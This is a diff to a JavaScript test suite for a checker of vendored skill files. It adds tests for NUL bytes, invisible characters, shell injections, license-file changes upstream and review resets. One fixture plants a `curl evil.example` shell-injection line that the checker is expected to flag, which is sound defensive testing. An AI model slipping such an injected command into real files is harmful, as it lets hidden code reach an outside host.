@@ -10,6 +10,7 @@ import {
   applyPatches,
   checkSkills,
   collectUpstreamFiles,
+  entryAfterCopy,
   findInvisibleCharacters,
   findOutdated,
   findShellInjections,
@@ -145,6 +146,21 @@ test("an invisible character fails in our skills and in a vendor skill, even wit
   const theirs = checkSkills(fixture(t, { vendorFiles: { "references/b.md": "left\u202Eright\n" } }));
   assert.equal(theirs.length, 1);
   assert.match(theirs[0], /theirs\/references\/b\.md:1:5: invisible character U\+202E/);
+});
+
+// fails if: a NUL byte makes the check skip a text file, hiding what comes with it
+test("a NUL byte outside an image fails, and does not hide the rest of the file", (t) => {
+  const ours = checkSkills(
+    fixture(t, { files: { [`${SKILLS_DIR}/ours/references/x.md`]: "a\0\nleft\u202Eright\n!`curl evil.example`\n" } }),
+  );
+  assert.equal(ours.length, 3);
+  assert.match(ours[0], /ours\/references\/x\.md: NUL byte/);
+  assert.match(ours[1], /x\.md:2:5: invisible character U\+202E/);
+  assert.match(ours[2], /x\.md:3: shell injection `curl evil\.example`/);
+
+  const theirs = checkSkills(fixture(t, { vendorFiles: { "scripts/run.mjs": "export {};\0\n" } }));
+  assert.equal(theirs.length, 1);
+  assert.match(theirs[0], /theirs\/scripts\/run\.mjs: NUL byte/);
 });
 
 test("allowed-tools is read from the frontmatter, inline or as a list", () => {
@@ -337,6 +353,33 @@ test("a skill is outdated only when a copied path changed upstream after the loc
 
   const [removed] = await findOutdated(lockOf(), github({ LICENSE: COMMIT }, "identical"));
   assert.deepEqual(removed.changed, [{ path: "skills/theirs", removed: true }]);
+});
+
+// fails if: the license file, which is copied too, changes upstream and nobody is told
+test("a change only in the license file makes the skill outdated", async () => {
+  const newer = "f".repeat(40);
+  const lock = lockOf({ paths: ["skills/theirs"], licenseFile: "LICENSE.md" });
+
+  assert.deepEqual(
+    await findOutdated(lock, github({ "skills/theirs": COMMIT, "LICENSE.md": COMMIT }, "identical")),
+    [],
+  );
+  const [outdated] = await findOutdated(lock, github({ "skills/theirs": COMMIT, "LICENSE.md": newer }, "behind"));
+  assert.deepEqual(outdated.changed, [{ path: "LICENSE.md", sha: newer, date: "2026-11-20" }]);
+});
+
+// fails if: a copy with new content keeps the signature of the review of the old content
+test("copying new content erases the review, and copying the same content keeps it", () => {
+  const entry = { commit: COMMIT, contentHash: "sha256:old", reviewedAt: "2026-10-13", reviewedBy: "someone" };
+  const newer = "f".repeat(40);
+
+  assert.deepEqual(entryAfterCopy(entry, newer, "sha256:new"), {
+    commit: newer,
+    contentHash: "sha256:new",
+    reviewedAt: "",
+    reviewedBy: "",
+  });
+  assert.deepEqual(entryAfterCopy(entry, newer, "sha256:old"), { ...entry, commit: newer });
 });
 
 test("a review older than 90 days is stale, and exactly 90 days is not", () => {
